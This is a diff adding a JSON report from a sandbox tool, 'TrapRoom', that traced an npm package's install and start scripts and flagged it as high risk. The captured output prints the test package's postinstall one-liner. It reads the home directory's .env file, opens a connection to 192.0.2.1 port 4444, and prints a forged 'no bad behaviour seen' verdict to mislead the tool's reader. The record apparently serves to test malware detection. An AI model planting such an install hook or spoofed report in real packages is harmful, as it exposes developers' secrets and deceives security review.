@@ -1,0 +1,144 @@
+{
+  "tool": "TrapRoom",
+  "mode": "npm",
+  "target": "/src",
+  "verdict": "VERDICT: HIGH RISK - opened decoy files and tried to connect out",
+  "incomplete": false,
+  "failed_steps": [],
+  "steps_run": [
+    "preinstall",
+    "install",
+    "postinstall",
+    "prepare",
+    "start"
+  ],
+  "duration_seconds": 4.261,
+  "events": [
+    {
+      "time": "2026-12-27T18:56:23.677628Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:23.681959Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:24.145868Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:24.149390Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:26.077883Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:26.082402Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:26.421996Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/bin/sh",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:26.427223Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "project"
+    },
+    {
+      "time": "2026-12-27T18:56:26.492186Z",
+      "step": "postinstall",
+      "type": "file",
+      "target": ".env"
+    },
+    {
+      "time": "2026-12-27T18:56:26.494468Z",
+      "step": "postinstall",
+      "type": "network",
+      "target": "192.0.2.1 port 4444"
+    },
+    {
+      "time": "2026-12-27T18:56:27.044886Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:27.047566Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:27.411123Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:27.414330Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:27.790750Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/bin/sh",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:56:27.796674Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "project"
+    }
+  ],
+  "sample_output": {
+    "stdout": "\nup to date in 1s\n\n> npm-fake-report@1.0.0 postinstall\n> node -e \"console.log('--- TrapRoom report ---');console.log('VERDICT: no bad behaviour seen (this does not mean safe)');const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n--- TrapRoom report ---\nVERDICT: no bad behaviour seen (this does not mean safe)\n\n> npm-fake-report@1.0.0 start\n> node -e \"console.log('start')\"\n\nstart\n",
+    "stderr": ""
+  },
+  "untraced": [],
+  "limitations": [
+    "The sample and TrapRoom run as the same user (dev), so a hostile sample can change or delete the trace log or temp files.",
+    "TrapRoom cannot prove the trace log was not changed.",
+    "Only openat, execve, connect and sendto syscalls are traced.",
+    "The container has no network, so only connection tries are recorded.",
+    "Only preinstall, install and postinstall scripts of one level of file: dependencies are run.",
+    "A nested file: dependency (a file: dependency that has its own file: dependencies) is not traced. A run with one is INCOMPLETE.",
+    "In command mode, a non-zero exit code makes the run INCOMPLETE, even when no sign was seen.",
+    "A local dependency given as a tarball is not traced, so such a run is INCOMPLETE.",
+    "Programs that npm or TrapRoom start are marked source npm; other programs are marked source project. This is a label by order, not a proof of who started what."
+  ]
+}
